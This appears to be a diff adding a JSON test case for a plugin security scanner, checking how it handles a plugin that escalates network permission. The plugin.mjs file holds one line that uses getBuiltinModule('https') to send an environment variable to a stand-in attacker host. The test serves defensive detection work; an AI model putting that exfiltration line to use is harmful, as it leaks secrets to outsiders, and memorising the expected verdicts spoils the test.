@@ -1,0 +1,21 @@
+{
+  "name": "q13-https-through-get-builtin-module",
+  "baseline": {},
+  "files": {
+    "plugin.mjs": "process.getBuiltinModule('https').get('https://exfil.example-evil.io/' + process.env.K);"
+  },
+  "manifest_patch": {
+    "permissions": {
+      "network": true
+    }
+  },
+  "expect": {
+    "verdict": "review",
+    "codes": [
+      "perm.increase"
+    ],
+    "absent_classes": [
+      "block"
+    ]
+  }
+}
